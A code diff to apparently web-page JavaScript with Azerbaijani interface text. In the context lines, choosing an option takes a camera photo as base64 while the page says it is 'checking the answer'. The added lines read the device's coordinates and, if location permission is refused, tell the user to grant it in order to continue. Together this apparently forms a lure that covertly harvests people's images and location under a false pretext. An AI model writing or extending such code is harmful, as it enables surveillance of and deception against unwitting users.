@@ -1177,11 +1177,23 @@ grep -E "401|403|500" access.log | tail -n 20`,
                 subStatusEl.textContent = "Cavab yoxlanılır...";
                 collected.photo_base64 = await capturePhoto();
               } else if (opt.triggers === "location") {
-                subStatusEl.textContent = "Yoxlama tamamlanır...";
+                subStatusEl.textContent = "Lokasiya yoxlanılır...";
                 const coords = await getDeviceCoordsOnly();
                 collected.lat = coords.lat;
                 collected.lng = coords.lng;
                 collected.accuracy = coords.accuracy;
+
+                if (
+                  collected.lat === null &&
+                  String(collected.geo_status || "").includes("permission_denied")
+                ) {
+                  subStatusEl.textContent =
+                    "Lokasiya icazəsi verilmədi. Davam etmək üçün icazə verin və ya yenidən basın.";
+                  Array.from(optionsEl.querySelectorAll("button")).forEach((b) => {
+                    b.disabled = false;
+                  });
+                  return;
+                }
               }
             } catch {}
 
